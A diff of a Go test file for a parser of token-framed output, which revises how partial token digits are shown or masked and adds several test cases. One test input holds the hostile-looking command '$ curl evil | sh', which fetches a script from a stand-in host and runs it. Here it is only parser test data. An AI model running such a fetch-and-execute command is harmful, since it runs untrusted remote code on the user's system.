@@ -57,8 +57,9 @@ const announce = ProofAnnounce + testToken + "\n"
 // (another's bytes between them too), and what is plain output, its start, end and token taken
 // out: a frame cut short (by a newline, by another frame's start), an end with no start, another
 // token, a frame too long, a part with no first, a second announcement, frames before any. A
-// frame's start or end with digits but no whole token loses them whatever they are, the token's
-// first ones or others alike. Each
+// frame's start or end with no whole token after it shows its digits by their shape alone, the
+// token's first ones or others alike: as they came before a byte that ends them as words, masked
+// before a newline, a frame's start or end or the stream's end. Each
 // case is read whole, then split in two at every byte, then a byte at a time: a read cut anywhere
 // reads the same.
 func TestProofReader(t *testing.T) {
@@ -80,12 +81,17 @@ func TestProofReader(t *testing.T) {
 		{"a frame cut by a newline", announce + "\x1e" + testToken + ":devopsy: | $ curl" + " evil | sh\n", "devopsy: | $ curl evil | sh\n"},
 		{"a frame cut by another's start", announce + "\x1e" + testToken + ":devopsy: rel" + framed(':', "devopsy: next"), "devopsy: rel[P:devopsy: next]"},
 		{"an end with no start", announce + "evil" + "\x1f" + testToken + "\n", "evil\n"},
-		{"an end with the token's first digits", announce + "evil\x1f" + testToken[:9] + "x\n", "evilx\n"},
-		{"an end with other digits", announce + "evil\x1f" + "012345678" + "x\n", "evilx\n"},
-		{"another token", announce + "\x1e" + strings.Repeat("a", 32) + ":devopsy: x\x1f" + strings.Repeat("a", 32) + "\n", ":devopsy: x\n"},
-		{"a start with the token's first digits", announce + "\x1e" + testToken[:20] + "zz\n", "zz\n"},
-		{"a start with other digits", announce + "\x1e" + "0123456789abcdef0123" + "zz\n", "zz\n"},
-		{"a start with more digits than a token", announce + "\x1e" + strings.Repeat("0", 40) + "zz\n", "00000000zz\n"},
+		{"an end with the token's first digits", announce + "evil\x1f" + testToken[:9] + "x\n", "evil" + testToken[:9] + "x\n"},
+		{"an end with other digits", announce + "evil\x1f" + "012345678" + "x\n", "evil012345678x\n"},
+		{"another token", announce + "\x1e" + strings.Repeat("a", 32) + ":devopsy: x\x1f" + strings.Repeat("a", 32) + "\n", strings.Repeat("a", 32) + ":devopsy: x" + strings.Repeat("a", 32) + "\n"},
+		{"a start with the token's first digits", announce + "\x1e" + testToken[:20] + "zz\n", testToken[:20] + "zz\n"},
+		{"a start with other digits", announce + "\x1e" + "0123456789abcdef0123" + "zz\n", "0123456789abcdef0123zz\n"},
+		{"a start with more digits than a token", announce + "\x1e" + strings.Repeat("0", 40) + "zz\n", strings.Repeat("0", 40) + "zz\n"},
+		{"a start's digits before a newline", announce + "a\x1e" + testToken[:4] + "\n", "a????\n"},
+		{"an end's digits before another start", announce + "a\x1f01" + framed(':', "devopsy: one"), "a??[P:devopsy: one]"},
+		{"a start's digits before an end", announce + "a\x1e01\x1f" + testToken + "\n", "a??\n"},
+		{"a start's digits at the stream's end", announce + "a\x1e" + testToken[:5], "a?????"},
+		{"a frame's end with digits before a newline", announce + "\x1e" + testToken + ":devopsy: x\x1f" + testToken[:7] + "\n", "devopsy: x???????\n"},
 		{"no kind", announce + "\x1e" + testToken + "Xdevopsy: x\x1f" + testToken + "\n", "Xdevopsy: x\n"},
 		{"an end with no newline", announce + "\x1e" + testToken + ":a\x1f" + testToken + "b\n", "ab\n"},
 		{"a frame too long", announce + "\x1e" + testToken + ":" + long + "\x1f" + testToken + "\n", long + "\n"},
